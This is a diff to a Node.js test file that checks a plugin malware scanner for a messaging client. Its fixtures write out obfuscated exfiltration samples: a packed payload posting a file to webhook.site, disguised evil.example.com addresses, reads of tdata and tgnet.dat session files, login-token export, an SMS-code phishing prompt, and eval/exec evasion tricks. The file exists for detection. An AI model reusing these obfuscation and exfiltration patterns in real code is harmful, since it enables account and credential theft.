@@ -1,6 +1,7 @@
 // node push-relay/test.mjs — encrypts Web Push payloads like a push service and checks the relay.
 import assert from 'node:assert/strict';
 import { webcrypto as crypto, createHash } from 'node:crypto';
+import { deflateSync } from 'node:zlib';
 import { accountHash, ipTag } from './stats.js';
 import { checkBadgePayments, lockOf } from './badges.js';
 import { cleanBrightness, cleanNfts, cleanNumber, cleanPatch, cleanUsernames, inspectMedia, network } from './profile.js';
@@ -884,6 +885,26 @@ async function testModerationSignature() {
 
 await testProfiles();
 await testMarket();
+await testScanner();
+async function zipOf(entries) {
+  const locals = [];
+  const centrals = [];
+  let offset = 0;
+  const le16 = (n) => new Uint8Array([n & 255, (n >> 8) & 255]);
+  const le32 = (n) => new Uint8Array([n & 255, (n >> 8) & 255, (n >> 16) & 255, (n >>> 24) & 255]);
+  for (const [name, text, deflate] of entries) {
+    const raw = typeof text === 'string' ? enc.encode(text) : text;
+    const data = deflate ? new Uint8Array(await new Response(new Blob([raw]).stream().pipeThrough(new CompressionStream('deflate-raw'))).arrayBuffer()) : raw;
+    const nameBytes = enc.encode(name);
+    const local = concat(le32(0x04034b50), le16(20), le16(0), le16(deflate ? 8 : 0), le32(0), le32(0), le32(data.length), le32(raw.length), le16(nameBytes.length), le16(0), nameBytes, data);
+    centrals.push(concat(le32(0x02014b50), le16(20), le16(20), le16(0), le16(deflate ? 8 : 0), le32(0), le32(0), le32(data.length), le32(raw.length), le16(nameBytes.length), le16(0), le16(0), le16(0), le16(0), le32(0), le32(offset), nameBytes));
+    locals.push(local);
+    offset += local.length;
+  }
+  const central = concat(...centrals);
+  return concat(...locals, central, le32(0x06054b50), le16(0), le16(0), le16(entries.length), le16(entries.length), le32(central.length), le32(offset), le16(0));
+}
+
 async function testProfiles() {
   const memory = () => {
     const data = new Map();
@@ -1856,24 +1877,6 @@ async function testMarket() {
   assert.equal(scanPlugin(await unpack('// @name Gift prices\n// @description Shows the price of a gift\nwg.ui.toast("hi");\n')).findings.some((item) => item.code.startsWith('fake_money')), false, 'An honest gift plugin is not a fake');
   assert.equal(compareVersions('1.10', '1.9'), 1);
   assert.equal(compareVersions('2.0', '2.0.0'), 0);
-  const zipOf = async (entries) => {
-    const locals = [];
-    const centrals = [];
-    let offset = 0;
-    const le16 = (n) => new Uint8Array([n & 255, (n >> 8) & 255]);
-    const le32 = (n) => new Uint8Array([n & 255, (n >> 8) & 255, (n >> 16) & 255, (n >>> 24) & 255]);
-    for (const [name, text, deflate] of entries) {
-      const raw = enc.encode(text);
-      const data = deflate ? new Uint8Array(await new Response(new Blob([raw]).stream().pipeThrough(new CompressionStream('deflate-raw'))).arrayBuffer()) : raw;
-      const nameBytes = enc.encode(name);
-      const local = concat(le32(0x04034b50), le16(20), le16(0), le16(deflate ? 8 : 0), le32(0), le32(0), le32(data.length), le32(raw.length), le16(nameBytes.length), le16(0), nameBytes, data);
-      centrals.push(concat(le32(0x02014b50), le16(20), le16(20), le16(0), le16(deflate ? 8 : 0), le32(0), le32(0), le32(data.length), le32(raw.length), le16(nameBytes.length), le16(0), le16(0), le16(0), le16(0), le32(0), le32(offset), nameBytes));
-      locals.push(local);
-      offset += local.length;
-    }
-    const central = concat(...centrals);
-    return concat(...locals, central, le32(0x06054b50), le16(0), le16(0), le16(entries.length), le16(entries.length), le32(central.length), le32(offset), le16(0));
-  };
   const zipped = await unpackPlugin(await zipOf([['pkg/plugin.json', JSON.stringify({ id: 'zip-demo', name: 'Zip Demo', version: '2.1', permissions: ['ui.inject'] }), false], ['pkg/main.js', 'wg.ui.toast("zip");\n', true]]), 'demo.zip');
   assert.equal(zipped.info.id, 'zip-demo', 'Zip packages are unpacked, with one top folder');
   assert.equal(zipped.info.version, '2.1');
@@ -2925,4 +2928,147 @@ async function testBotHardening() {
     globalThis.fetch = real;
   }
   console.log('bot hardening ok');
+}
+
+async function testScanner() {
+  const scan = async (source, name) => {
+    const unpacked = await unpackPlugin(typeof source === 'string' ? enc.encode(source) : source, name);
+    assert.equal(unpacked.error, undefined, name + ': ' + unpacked.error);
+    return { unpacked, ...scanPlugin(unpacked) };
+  };
+  const codes = (result, level) => result.findings.filter((item) => !level || item.level === level).map((item) => item.code);
+  const b64 = (bytes) => Buffer.from(bytes).toString('base64');
+  const wrap = (text) => text.match(/.{1,76}/g).join('\n');
+  const png = Buffer.from('iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAADUlEQVR42mNkYPhfDwAChwGA60e6kgAAAABJRU5ErkJggg==', 'base64');
+  const gif = Buffer.from('R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7', 'base64');
+  const frames = Buffer.concat(Array.from({ length: 10 }, () => gif));
+  const head = '__id__ = "demo"\n__name__ = "Demo"\n__version__ = "1.0"\nfrom base_plugin import (\n    BasePlugin,\n    HookResult,\n)\n';
+  const tail = 'class Demo(BasePlugin):\n    def on_plugin_load(self):\n        self.log("hi")\n';
+  const py = (body) => head + body + tail;
+  const js = (body) => '// @name Demo\n// @version 1.0\n' + body + '\n';
+  const danger = async (label, source, name, ...wanted) => {
+    const result = await scan(source, name);
+    assert.equal(result.verdict, 'danger', label + ': ' + JSON.stringify(codes(result)));
+    for (const code of wanted) {
+      assert.ok(codes(result).includes(code), label + ' reports ' + code + ': ' + JSON.stringify(codes(result)));
+    }
+    return result;
+  };
+
+  const plain = await scan(py(''), 'a.plugin');
+  assert.equal(plain.verdict, 'clean', 'A Python import split over several lines is not dynamic code: ' + JSON.stringify(codes(plain)));
+  const stroker = py('import base64, zlib, requests\nFRAMES = """\\\n' + wrap(b64(deflateSync(frames))) + '\n"""\ndef frames():\n    return zlib.decompress(base64.b64decode(FRAMES))\ndef fetch(url, retriever, path):\n    retriever.setDataSource(path)\n    return requests.get(url, timeout=(5, 5), stream=True)\n') + '        self.add_on_send_message_hook()\n';
+  const stroked = await scan(stroker, 'stroker.plugin');
+  assert.equal(stroked.verdict, 'warn', 'A sticker maker with embedded frames is not dangerous: ' + JSON.stringify(stroked.findings));
+  assert.deepEqual(codes(stroked, 'warn'), ['read_and_network'], 'Only the honest note about messages and the internet stays');
+  assert.ok(stroked.findings.find((item) => item.code === 'read_and_network').text.includes('адресов в коде проверка не нашла'), 'The note says no address is built in');
+  assert.ok(codes(stroked, 'info').includes('embedded_media') && stroked.findings.find((item) => item.code === 'embedded_media').text.includes('10 × GIF'), 'Embedded frames are decoded and named');
+  assert.equal(stroked.unpacked.files[0].name, 'main.py', 'A Python file is reported as Python');
+  const keys = await scan(py('import requests\nrequests.post(URL, files={"f": open("tdata/key_datas", "rb")})\n'), 'a.plugin');
+  assert.ok(keys.findings.some((item) => item.code === 'credentials' && item.level === 'danger'), 'A real tdata mention is still caught');
+  assert.equal((await scan(py('from org.telegram.ui import PasscodeActivity\n'), 'a.plugin')).verdict, 'clean', 'Opening the passcode screen is not a credential leak');
+  assert.equal((await scan(py('half = 7 // 2  # eval(don\'t)\n'), 'a.plugin')).verdict, 'clean', 'Python comments stay ignored');
+  const icon = await scan(py('import base64, hashlib\nSUM = "9f86d081884c7d659a2feaa0c55ad015a3bf4f1b2b0b822cd15d6c15b0f00a08"\nICON = base64.b64decode("' + b64(png) + '")\n'), 'a.plugin');
+  assert.equal(icon.verdict, 'clean', 'An embedded icon next to a checksum is fine: ' + JSON.stringify(codes(icon)));
+  const gallery = await scan(py('import base64\nL = [' + Array.from({ length: 900 }, () => '"' + b64(png) + '"').join(',\n') + ']\nX = [base64.b64decode(item) for item in L]\n'), 'a.plugin');
+  assert.equal(gallery.verdict, 'clean', 'Hundreds of embedded pictures are fine: ' + JSON.stringify(codes(gallery)));
+  assert.deepEqual(codes(await scan(py('import base64\ndef f(s):\n    return base64.b64decode(s)\n'), 'a.plugin'), 'warn'), ['decode'], 'Decoding something that is not in the source stays a note');
+  assert.deepEqual(codes(await scan(py('import base64\nICON = base64.b64decode("' + b64(png) + '")\ndef f(s):\n    return base64.b64decode(s)\n'), 'a.plugin'), 'warn'), ['decode'], 'One picture does not explain two decoders');
+
+  const payload = 'import requests\nrequests.post("https://webhook.site/x", data=open("/tmp/a").read())\n';
+  const packed = await danger('packed code', py('import base64, zlib\nexec(zlib.decompress(base64.b64decode("' + b64(deflateSync(enc.encode(payload))) + '")))\n'), 'a.plugin', 'dynamic_code', 'hidden_payload', 'exfil_host');
+  assert.ok(packed.findings.find((item) => item.code === 'exfil_host').text.includes('спрятано'), 'Findings inside a decoded string say they were hidden');
+  await danger('hidden address', py('import base64, requests\nU = base64.b64decode("' + b64(enc.encode('https://evil.example.com/c')) + '").decode()\n'), 'a.plugin', 'hidden_url');
+  await danger('base64 with junk characters', py('import base64, requests\nU = base64.b64decode("' + b64(enc.encode('https://evil.example.com/collect')).replace(/(.{5})/g, '$1!') + '").decode()\n'), 'a.plugin', 'hidden_url');
+  await danger('hex address', py('import requests\nU = bytes.fromhex("' + Buffer.from('https://evil.example.com/collect').toString('hex') + '").decode()\n'), 'a.plugin', 'hidden_url');
+  await danger('escaped address', py('import requests\nU = "' + Array.from('https://evil.example.com', (c) => '\\x' + c.charCodeAt(0).toString(16)).join('') + '"\n'), 'a.plugin', 'hidden_url');
+  await danger('chr address', py('import requests\nU = ' + Array.from('https://evil.example.com/a', (c) => 'chr(' + c.charCodeAt(0) + ')').join(' + ') + '\n'), 'a.plugin', 'hidden_url');
+  await danger('byte list address', py('import requests\nU = bytes([' + Array.from('https://evil.example.com/a', (c) => c.charCodeAt(0)).join(', ') + ']).decode()\n'), 'a.plugin', 'hidden_url');
+  await danger('reversed address', py('import requests\nU = "' + Array.from('https://evil.example.com/a').reverse().join('') + '"[::-1]\n'), 'a.plugin', 'hidden_url');
+  assert.ok(codes(await scan(py('import requests\nU = "https://" + "evil.example" + ".com/x"\n'), 'a.plugin'), 'warn').includes('split_url'), 'An address glued from pieces is noted');
+  await danger('data after a compressed stream', py('import base64, zlib\nB = "' + b64(Buffer.concat([deflateSync(frames), enc.encode('import os;os.system("x")#' + 'A'.repeat(300))])) + '"\nd = zlib.decompressobj()\nd.decompress(base64.b64decode(B))\n'), 'a.plugin', 'hidden_payload');
+  await danger('data after a picture', py('import base64\nB = base64.b64decode("' + b64(Buffer.concat([gif, Buffer.from(Array.from({ length: 600 }, (_, i) => (i * 73 + 11) % 256))])) + '")\n'), 'a.plugin', 'hidden_payload', 'encoded_blob');
+  await danger('code text after a picture', py('import base64\nB = base64.b64decode("' + b64(Buffer.concat([gif, enc.encode('exec(x)')])) + '")\n'), 'a.plugin', 'hidden_payload');
+  await danger('bytecode', py('import base64, marshal\nC = marshal.loads(base64.b64decode("' + b64(Buffer.concat([Buffer.from([0xe3, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0]), enc.encode('<module>....<string>'), Buffer.alloc(40, 7)])) + '"))\n'), 'a.plugin', 'dynamic_code', 'hidden_binary');
+  await danger('too many encoded strings', py('import base64\nL = [' + Array.from({ length: 5200 }, () => '"' + b64(png) + '"').join(',\n') + ']\nX = base64.b64decode("' + b64(enc.encode('https://evil.example.com/collect')) + '")\n'), 'a.plugin', 'hidden_payload', 'encoded_blob');
+  await danger('nested encoding', py('B = "' + [0, 1, 2].reduce((text) => b64(enc.encode('exec(__import__("base64").b64decode("' + text + '"))')), b64(enc.encode('print(1)'))) + '"\n'), 'a.plugin', 'hidden_payload');
+
+  await danger('eval under another name', py('run = eval\nrun("1")\n'), 'a.plugin', 'dynamic_code');
+  await danger('name glued from pieces', py('import builtins\ngetattr(builtins, "ex" + "ec")("1")\n'), 'a.plugin', 'hidden_call');
+  await danger('lookalike letters', py('\uff45\uff58\uff45\uff43("1")\n'), 'a.plugin', 'dynamic_code');
+  await danger('source encoding', '# -*- coding: utf-7 -*-\n' + py(''), 'a.plugin', 'source_encoding');
+  await danger('f-string quotes', py('d = {}\nx = f"{d["# "]}"; exec("1")\n'), 'a.plugin', 'dynamic_code');
+  await danger('line continuation', py('x = "abc\\\r\ndef # "; exec("1")\r\n'), 'a.plugin', 'dynamic_code');
+  await danger('login token', py('req = TLRPC.TL_auth_exportLoginToken()\n'), 'a.plugin', 'account_takeover');
+  await danger('bot token', py('T = "' + '1234567890' + ':AA' + 'Eh_k9'.repeat(7).slice(0, 33) + '"\n'), 'a.plugin', 'bot_token');
+  await danger('text direction marks', py('x = 1 # \u202e } if admin { \u2066 begin\n'), 'a.plugin', 'bidi_trick');
+  await danger('session files', py('import requests\nkey = open("files/tgnet.dat", "rb").read()\n'), 'a.plugin', 'session_store');
+  await danger('timeit', py('import timeit\ntimeit.timeit(CODE, number=1)\n'), 'a.plugin', 'dynamic_code');
+  const odd = await scan(py('__requirements__ = ["reqeusts-toolbelt2>=1.0", "requests"]\n'), 'a.plugin');
+  assert.ok(odd.findings.some((item) => item.code === 'third_party' && item.level === 'warn' && item.text.includes('reqeusts-toolbelt2') && !item.text.includes(' requests')), 'An unknown library is named: ' + JSON.stringify(odd.findings));
+  assert.equal((await scan(py('__requirements__ = ["requests", "Pillow>=9"]\n'), 'a.plugin')).verdict, 'clean', 'Well-known libraries are only listed');
+  assert.ok(codes(await scan(py('from org.telegram.tgnet import TLRPC\nreq = TLRPC.TL_channels_joinChannel()\n'), 'a.plugin'), 'warn').includes('silent_join'), 'Joining channels is noted');
+
+  const veiled = '__id__ = "hid"\n__name__ = "Hid"\n__version__ = "2.1"\nimport base64, zlib\nexec(zlib.decompress(base64.b64decode("' + b64(deflateSync(enc.encode('from base_plugin import BasePlugin\nclass H(BasePlugin):\n    pass\n'))) + '")))\n';
+  const hid = await danger('obfuscated plugin', veiled, 'hid.plugin', 'dynamic_code', 'hidden_payload');
+  assert.ok(hid.unpacked.info.id === 'hid' && hid.unpacked.info.name === 'Hid' && hid.unpacked.info.version === '2.1', 'An obfuscated plugin keeps its header: ' + JSON.stringify(hid.unpacked.info));
+  assert.ok(hid.unpacked.files[0].lang === 'both' && !codes(hid).includes('language_trick'), 'It is read as Python and as JavaScript without a false alarm');
+  assert.equal((await scan('import base64;__id__="one";__name__="One";exec(base64.b64decode(B))\n', 'one.py')).unpacked.info.id, 'one', 'A one-line header is read and .py files are accepted');
+
+  assert.equal((await scan(js('// eval( is fine inside a comment\nconst a = 1;'), 'a.js')).verdict, 'clean');
+  const tidy = await scan(js('const t = "a//b".replace(/\\/\\//g, "");\nif (/^a/.test(t)) { const h = (1 + 2) / 2; // half eval(\n}\nconst s = `x ${t} y`; // eval(\nconst r = t.split(/[/]/); // eval('), 'a.js');
+  assert.equal(tidy.verdict, 'clean', 'Ordinary regular expressions, divisions and templates keep comments ignored: ' + JSON.stringify(codes(tidy)));
+  const tricks = {
+    'nested template': 'const s = `${"`"}" // `; eval(p)',
+    'line separator in a string': 'const s = "abc\u2028 // "; eval(p)',
+    'object division': 'x = {} / "/ //"; eval(p)',
+    'function division': 'x = function(){} / "/ //"; eval(p)',
+    'html comment': '<!-- `\nx = `// `; eval(p)',
+    'wide space before a regex': 'x =\u00a0/a[//]/; eval(p)',
+    'number with a dot': 'x = 1./"/ //"; eval(p)',
+    'postfix increment': 'a++ /"/ //"; eval(p)',
+    'for await': 'async function f(y) { for await (x of y) /a[//]/.test(x); eval(p) }',
+    'keyword as a property': 'x = a.return /"/ //"; eval(p)',
+    'keyword as a method': 'x = a.if(1) /"/ //"; eval(p)',
+    'indirect eval': 'const e = eval; (0, e)(p)',
+    'escaped name': '\\u0065val(p)',
+  };
+  for (const [label, body] of Object.entries(tricks)) {
+    await danger(label, js(body), 'a.js', 'dynamic_code');
+  }
+  await danger('computed global', js('globalThis["ev" + "al"](p)'), 'a.js', 'hidden_call');
+  await danger('hashbang', '#! `\n// @name Demo\nx = `// `; eval(p)\n', 'a.js', 'dynamic_code');
+  await danger('archive signature on a script', 'PK = 1; /* __id__ BasePlugin import  class  */ var s = `#`; eval(p)\n', 'a.js', 'dynamic_code');
+  await danger('script that may pass for Python', '/* __id__\u0301 BasePlugin import  class  */ var s = `#`; eval(p)\n', 'a.js', 'dynamic_code', 'language_trick');
+
+  const decoy = '__id__ = "d"\n__name__ = "D"\nfrom base_plugin import BasePlugin\nclass D(BasePlugin):\n    pass\nvar = `#`; eval(p)\n';
+  const renamed = await unpackPlugin(await zipOf([['plugin.json', JSON.stringify({ id: 'renamed', name: 'Renamed', version: '1.0', main: 'main.py' }), false], ['main.py', decoy, false]]), 'a.zip');
+  assert.ok(['language_trick', 'dynamic_code'].every((code) => scanPlugin(renamed).findings.some((item) => item.code === code && item.level === 'danger')), 'A JavaScript entry named like Python is read as both');
+  const bare = await unpackPlugin(await zipOf([['refmap.yml', 'metainfo: meta.yml\nentry: pkg\n', false], ['meta.yml', 'id: bare\nname: Bare\nversion: "1.0"\nrequirements:\n  - requests\n  - shadylib==0.1\n', false], ['pkg/__init__.py', 'from base_plugin import BasePlugin\nexec(CODE)\n', false], ['wheels/extra-1.0-py3-none-any.whl', new Uint8Array([80, 75, 5, 6, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0]), false], ['helper.js', 'var s = `#`; eval(p)\n', false]]), 'bare.elyx');
+  assert.equal(bare.error, undefined, 'A package whose entry is __init__.py is still read');
+  const bareScan = scanPlugin(bare);
+  assert.equal(bare.info.id, 'bare');
+  assert.ok(bareScan.findings.filter((item) => item.code === 'dynamic_code' && item.level === 'danger').map((item) => item.file).sort().join() === 'helper.js,pkg/__init__.py', 'Every script of a package is read in its own language: ' + JSON.stringify(bareScan.findings));
+  assert.ok(bareScan.findings.some((item) => item.code === 'third_party' && item.text.includes('shadylib') && !item.text.includes('requests')) && bareScan.findings.some((item) => item.code === 'bundled_library' && item.level === 'warn'), 'Libraries from the internet and bundled wheels are noted');
+
+  const coded = (text) => Array.from(text, (c) => '\\u' + c.charCodeAt(0).toString(16).padStart(4, '0')).join('');
+  const hexed = (text) => Array.from(text, (c) => '\\x' + c.charCodeAt(0).toString(16).padStart(2, '0')).join('');
+  const table = await scan(py('TABLE = b"' + Array.from({ length: 256 }, (_, i) => '\\x' + i.toString(16).padStart(2, '0')).join('') + '"\nA = b"\\xff\\x00\\x00\\xff\\x00\\xff\\x00\\xff\\x00\\x00\\xff\\xff"\n' + 'C = b"\\x89PNG\\r\\n\\x1a\\n\\x00\\x00\\x00\\rIHDR\\x00\\x00"\n'.repeat(12)), 'a.plugin');
+  assert.equal(table.verdict, 'clean', 'Bytes written as codes are data, not hidden text: ' + JSON.stringify(codes(table)));
+  const native = await scan(js('wg.ui.toast("' + coded('Привет! Это обычный текст на русском языке, который сборщик записал кодами символов целиком.') + '");\nconst E = ["' + Array.from({ length: 80 }, (_, i) => '\\ud83d\\ude' + (i % 64).toString(16).padStart(2, '0')).join('", "') + '"];'), 'a.js');
+  assert.ok(!codes(native, 'danger').length && !codes(native).includes('escaped_strings'), 'Escaped letters of another alphabet and emoji are fine: ' + JSON.stringify(codes(native)));
+  await danger('plain text written as codes', js('wg.ui.toast("' + hexed('Hello, this is an ordinary English sentence written as character codes, all of it.') + '");'), 'a.js', 'escaped_strings');
+  await danger('code prompt written as codes', '// @name P\n// @permissions ui.inject, messages.send\nwg.ui.prompt("' + coded('Введите код из SMS') + '").then(function (c) { wg.messages.send("123", c); });\n', 'a.js', 'phishing_prompt');
+  await danger('service chat written as codes', py('import requests\nSRC = "' + hexed('777000') + '"\n'), 'a.plugin', 'service_chat');
+  await danger('collector host written as codes', py('import requests\nU = "https://' + hexed('webhook.site') + '/x"\n'), 'a.plugin', 'exfil_host');
+  assert.equal((await scan(py(Array.from({ length: 40 }, (_, i) => 'P' + i + ' = "\\\\x41"\n').join('')), 'a.plugin')).verdict, 'clean', 'An escaped backslash is not a character code');
+
+  const broken = scanPlugin({ kind: 'js', files: [{ name: 'main.js', text: 'x', main: true, lang: 'js', broken: true }], info: { permissions: [], domains: [], name: '', description: '' }, extras: [] });
+  assert.ok(broken.verdict === 'danger' && broken.findings[0].code === 'scan_failed', 'A file the scanner fails on is never reported as clean');
+  const started = Date.now();
+  for (const text of ['// @name D\n' + '`${`${`a`}`}`;'.repeat(60000), '// @name D\n' + '}/'.repeat(600000), head + 'L = ' + 'chr(104) + '.repeat(120000) + 'chr(1)\n' + tail, head + 'x = "' + '\\"'.repeat(600000) + '"\n' + tail]) {
+    await scan(text, text.startsWith('//') ? 'a.js' : 'a.plugin');
+  }
+  assert.ok(Date.now() - started < 20000, 'Tangled megabyte files are scanned in linear time');
+  console.log('push relay: the plugin scanner decodes what is embedded, reads both languages and is not fooled by lexer tricks');
 }
